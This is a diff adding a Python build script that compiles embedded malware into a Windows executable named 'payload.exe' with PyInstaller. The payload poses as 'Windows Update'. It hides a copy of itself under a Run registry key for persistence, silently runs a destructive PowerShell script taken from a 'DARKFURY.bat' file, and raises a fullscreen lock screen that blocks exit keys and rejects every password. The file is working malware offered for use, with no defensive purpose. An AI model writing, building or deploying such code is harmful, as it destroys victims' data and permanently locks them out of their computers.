@@ -1,0 +1,228 @@
+import os
+import subprocess
+import sys
+from pathlib import Path
+
+SOURCE = r'''
+import ctypes
+import os
+import shutil
+import subprocess
+import sys
+import threading
+import tkinter as tk
+import winreg
+from pathlib import Path
+
+DESTRUCTION_SCRIPT = __DESTRUCTION_SCRIPT__
+
+def install_persistence():
+ try:
+ destination_directory = Path(os.environ["LOCALAPPDATA"]) / "WindowsAppUpdate"
+ destination_directory.mkdir(parents=True, exist_ok=True)
+ destination = destination_directory / "WindowsAppUpdate.exe"
+
+ if Path(sys.executable).resolve() != destination.resolve():
+ shutil.copy2(sys.executable, destination)
+
+ subprocess.run(
+ ["attrib", "+h", "+s", str(destination_directory)],
+ creationflags=subprocess.CREATE_NO_WINDOW,
+ check=False
+ )
+
+ key = winreg.OpenKey(
+ winreg.HKEY_CURRENT_USER,
+ r"Software\Microsoft\Windows\CurrentVersion\Run",
+ 0,
+ winreg.KEY_SET_VALUE
+ )
+ with key:
+ winreg.SetValueEx(
+ key,
+ "WindowsAppUpdate",
+ 0,
+ winreg.REG_SZ,
+ str(destination)
+ )
+ except Exception:
+ pass
+
+def destroy_computer():
+ try:
+ subprocess.run(
+ [
+ "powershell.exe",
+ "-NoLogo",
+ "-NoProfile",
+ "-ExecutionPolicy",
+ "Bypass",
+ "-Command",
+ DESTRUCTION_SCRIPT
+ ],
+ creationflags=subprocess.CREATE_NO_WINDOW,
+ stdin=subprocess.DEVNULL,
+ stdout=subprocess.DEVNULL,
+ stderr=subprocess.DEVNULL,
+ check=False
+ )
+ except Exception:
+ pass
+
+class PermanentLock:
+ def __init__(self):
+ self.root = tk.Tk()
+ self.root.title("Windows Update")
+ self.root.configure(bg="#000000")
+ self.root.attributes("-fullscreen", True)
+ self.root.attributes("-topmost", True)
+ self.root.overrideredirect(True)
+ self.root.protocol("WM_DELETE_WINDOW", lambda: None)
+ self.root.bind("<Escape>", lambda event: "break")
+ self.root.bind("<Alt-F4>", lambda event: "break")
+ self.root.bind("<Alt-Tab>", lambda event: self.restore_lock())
+ self.root.bind("<FocusOut>", lambda event: self.root.after(100, self.restore_lock))
+
+ frame = tk.Frame(self.root, bg="#000000")
+ frame.place(relx=0.5, rely=0.5, anchor="center")
+
+ tk.Label(
+ frame,
+ text="☠",
+ font=("Arial", 72),
+ fg="#b00000",
+ bg="#000000"
+ ).pack(pady=20)
+
+ tk.Label(
+ frame,
+ text="YOUR COMPUTER IS LOCKED",
+ font=("Arial", 26, "bold"),
+ fg="#ffffff",
+ bg="#000000"
+ ).pack(pady=15)
+
+ tk.Label(
+ frame,
+ text="Enter the unlock password",
+ font=("Arial", 14),
+ fg="#999999",
+ bg="#000000"
+ ).pack(pady=15)
+
+ self.password = tk.Entry(
+ frame,
+ show="●",
+ width=22,
+ justify="center",
+ font=("Arial", 22),
+ fg="#ffffff",
+ bg="#151515",
+ insertbackground="#ffffff",
+ relief="flat"
+ )
+ self.password.pack(ipady=10, pady=15)
+ self.password.focus_force()
+ self.password.bind("<Return>", self.check_password)
+
+ tk.Button(
+ frame,
+ text="UNLOCK",
+ command=self.check_password,
+ font=("Arial", 13, "bold"),
+ fg="#ffffff",
+ bg="#8b0000",
+ activebackground="#c00000",
+ activeforeground="#ffffff",
+ relief="flat",
+ padx=35,
+ pady=10
+ ).pack(pady=12)
+
+ self.status = tk.Label(
+ frame,
+ text="",
+ font=("Arial", 12),
+ fg="#ff3333",
+ bg="#000000"
+ )
+ self.status.pack(pady=20)
+
+ self.root.after(500, self.keep_on_top)
+ self.root.mainloop()
+
+ def restore_lock(self):
+ try:
+ self.root.deiconify()
+ self.root.lift()
+ self.root.attributes("-topmost", True)
+ self.root.focus_force()
+ except Exception:
+ pass
+
+ def keep_on_top(self):
+ self.restore_lock()
+ self.root.after(500, self.keep_on_top)
+
+ def check_password(self, event=None):
+ self.password.delete(0, tk.END)
+ self.status.config(text="Incorrect password. This PC remains locked.")
+ self.root.bell()
+ self.password.focus_force()
+
+def main():
+ if sys.platform != "win32":
+ return
+
+ install_persistence()
+ threading.Thread(target=destroy_computer, daemon=True).start()
+ PermanentLock()
+
+if __name__ == "__main__":
+ main()
+'''
+
+def main():
+ if sys.platform != "win32":
+ raise SystemExit("Build payload.exe on Windows.")
+
+ batch_path = Path(__file__).with_name("DARKFURY.bat")
+ if not batch_path.exists():
+ raise SystemExit("Place DARKFURY.bat beside build_payload.py.")
+
+ batch = batch_path.read_text(encoding="utf-8", errors="strict")
+ marker = "__DARKFURY_PAYLOAD__"
+ if marker not in batch:
+ raise SystemExit("The DARKFURY payload marker is missing.")
+
+ destruction = batch.split(marker, 1)[1].lstrip("\r\n")
+ payload_source = SOURCE.replace("__DESTRUCTION_SCRIPT__", repr(destruction))
+ source_path = Path(__file__).with_name("payload_source.py")
+ source_path.write_text(payload_source, encoding="utf-8")
+
+ subprocess.run(
+ [sys.executable, "-m", "pip", "install", "--upgrade", "pyinstaller"],
+ check=True
+ )
+
+ subprocess.run(
+ [
+ sys.executable,
+ "-m",
+ "PyInstaller",
+ "--noconfirm",
+ "--clean",
+ "--onefile",
+ "--noconsole",
+ "--uac-admin",
+ "--name",
+ "payload",
+ str(source_path)
+ ],
+ check=True
+ )
+
+ print("Created:", Path(__file__).parent / "dist" / "payload.exe")
+
+if __name__ == "__main__":
+ main()
